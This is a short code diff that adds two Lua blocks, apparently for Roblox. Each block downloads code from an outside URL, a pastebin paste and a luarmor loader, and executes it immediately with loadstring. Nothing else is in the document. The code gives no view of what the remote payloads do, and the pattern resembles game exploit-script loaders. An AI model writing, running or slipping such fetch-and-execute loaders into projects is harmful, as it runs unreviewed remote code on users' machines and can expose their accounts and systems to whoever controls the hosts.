@@ -1,0 +1,7 @@
+task.spawn(function()
+  loadstring(game:HttpGet("https://pastebin.com/raw/34HHUB0S"))()
+end)
+
+task.spawn(function()
+   loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/fd920d2c87a95ee573d6fde239b63d15.lua"))()
+end)
